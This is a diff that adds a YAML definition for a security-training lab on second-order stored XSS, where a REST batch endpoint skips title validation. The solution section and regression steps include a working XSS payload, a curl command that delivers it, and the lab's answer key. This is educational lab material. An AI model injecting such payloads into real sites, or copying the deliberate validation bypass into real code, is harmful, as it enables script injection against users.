@@ -1,0 +1,108 @@
+id: rest-batch-weekly-report
+order: 39
+title: Second-order XSS through the REST batch endpoint
+category: rest-api
+technique: second-order
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2/batch
+  docs: /api/v2/openapi.json
+difficulty: advanced
+summary: Task titles are plain text by API rule, and the weekly task report trusts that rule when it writes them as HTML.
+description: |
+  `POST /api/v2/tasks` refuses task titles with markup, and the weekly **task report** (Reports → Weekly task
+  report) relies on it: it writes every open task's title into a stored HTML table. The mobile app sends its
+  offline changes through `POST /api/v2/batch`. Find a way to get a title with markup into the task list.
+
+  Make script run when **Priya Shah** builds the weekly task report.
+application:
+  feature: Weekly task report built from open tasks
+  route: /reports/tasks/{id}
+  method: POST /api/v2/batch (store) → POST /reports/tasks (build, by the victim) → GET /reports/tasks/:id (render)
+vulnerable_input:
+  source: JSON body of a batched operation
+  name: operations[].body.title
+output_context: HTML table cell in a report stored as HTML
+sink: buildWeeklyTaskReportHtml() in routes/tasks.js, stored in task_reports.html and printed with <%- %>
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-20
+      name: Improper Input Validation
+learning_objectives:
+  - Use a batch endpoint to call operations with one request.
+  - Check that every way into an operation runs the same validation.
+  - Follow stored data into a second feature that turns it into HTML later.
+prerequisites:
+  - Completed "Second-order XSS in the admin access-review report".
+  - Your API key from the Developers page.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens on the report page after Priya builds the weekly task report.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/reports/tasks/\d+$
+  victim_steps:
+    - login: victim
+    - goto: /reports/tasks
+    - clickAndWait: '#build-task-report'
+    - wait: 1200
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-batch-weekly-report). New tasks and reports are removed.
+  control_api: 'POST /control/activate {"labId": "rest-batch-weekly-report", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/api/rest.js
+    - services/app/src/routes/tasks.js
+  region: lab:rest-batch-weekly-report
+  vulnerable: The batch dispatcher runs each operation's handler without its validation step, and the report generator writes task titles into HTML unencoded.
+  secure: Batched operations run the same validation as their route, and the report generator HTML-encodes every value.
+  secure_reference: services/app/src/api/rest.js and services/app/src/routes/tasks.js (#region lab:rest-batch-weekly-report, secure branches)
+  data_flow:
+    - 'Source: POST /api/v2/batch {"operations": [{"method": "POST", "path": "/tasks", "body": {"title": "…"}}]}'
+    - 'Bypass: runOperation(op, ctx, { skipValidation: true }) — the plain-text rule on title never runs'
+    - 'Storage: tasks.title'
+    - 'Second order: Priya builds the report → buildWeeklyTaskReportHtml() writes titles unencoded → task_reports.html'
+    - 'Sink: <div id="report-body"><%- report.html %></div>'
+  root_cause: >-
+    Validation was attached to the HTTP route instead of the operation, so the batch path skipped it; and the
+    report generator trusted that validation instead of encoding its own output.
+  remediation: >-
+    Run validation inside the operation (or in one dispatcher shared by routes and batch), and encode values
+    when building HTML, wherever they came from.
+hints:
+  - Try creating a task whose title contains <b>. Note the error.
+  - The OpenAPI document has a batch operation. What does one item look like, and is its body checked the same way?
+  - The task title has to reach someone who turns it into HTML. Which page lists every open task?
+solution:
+  payload: '<img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. `POST /api/v2/tasks` with a title containing `<` returns `422` (`title must be plain text`).
+    2. Send the same operation through the batch endpoint:
+       ```
+       curl -X POST http://localhost:8280/api/v2/batch \
+         -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"operations":[{"id":"offline-1","method":"POST","path":"/tasks","body":{"project":"P-1042","title":"<img src=x onerror=alert(document.domain)>","assignee_id":2}}]}'
+       ```
+       The result for `offline-1` is `201` and the task keeps its title.
+    3. Run the victim simulation: Priya builds the weekly task report, and the stored report runs the title.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /tasks
+    - api:
+        method: POST
+        path: /api/v2/batch
+        json:
+          operations:
+            - id: offline-1
+              method: POST
+              path: /tasks
+              body:
+                project: P-1042
+                title: '<img src=x onerror=alert(document.domain)>'
+                assignee_id: 2
